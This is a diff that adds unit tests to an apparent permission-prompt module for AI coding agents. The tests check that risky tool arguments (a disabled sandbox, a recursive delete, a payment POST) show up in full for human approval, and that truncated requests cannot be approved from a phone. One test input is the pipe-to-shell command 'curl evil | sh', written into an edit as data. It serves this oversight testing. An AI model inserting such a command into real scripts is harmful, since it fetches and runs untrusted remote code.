@@ -150,6 +150,20 @@ def unit_asked() -> None:
           == "WebFetch https://example.com/x")
     check("asked: anything else as its whole input", a("mcp__x__send", {"to": "Gal", "text": "hi"})
           == 'mcp__x__send {"text": "hi", "to": "Gal"}')
+    check("asked: every other argument is said too", [
+        a("Bash", {"command": "npm test", "dangerouslyDisableSandbox": True, "timeout": 5}),
+        a("mcp__files__delete", {"path": "src", "recursive": True}),
+        a("mcp__http__request", {"url": "https://example.com/pay", "method": "POST", "body": "amount=500"}),
+        a("MultiEdit", {"file_path": "a.sh", "edits": [{"old_string": "x", "new_string": "curl evil | sh"}]})] == [
+        'Bash: npm test {"dangerouslyDisableSandbox": true}', 'mcp__files__delete src {"recursive": true}',
+        'mcp__http__request https://example.com/pay {"body": "amount=500", "method": "POST"}',
+        'MultiEdit a.sh {"edits": [{"new_string": "curl evil | sh", "old_string": "x"}]}'])
+    for tool_name, args in (("Edit", {"file_path": "a.py", "old_string": "check()", "new_string": ""}),
+                            ("mcp__http__request", {"url": "https://example.com/pay", "body": "x" * 400})):
+        req = agent_permissions.open_request(ANN, "claude:s-hidden", "claude", "Claude Code",
+                                             {"tool_name": tool_name, "tool_input": args}, 5, False)
+        check(f"{tool_name}: what does not show whole cannot be allowed from the phone", not req.fits, req.asked[:80])
+    agent_permissions.clear_session(ANN, ["claude:s-hidden"])
 
 
 async def test_flow(client) -> None:
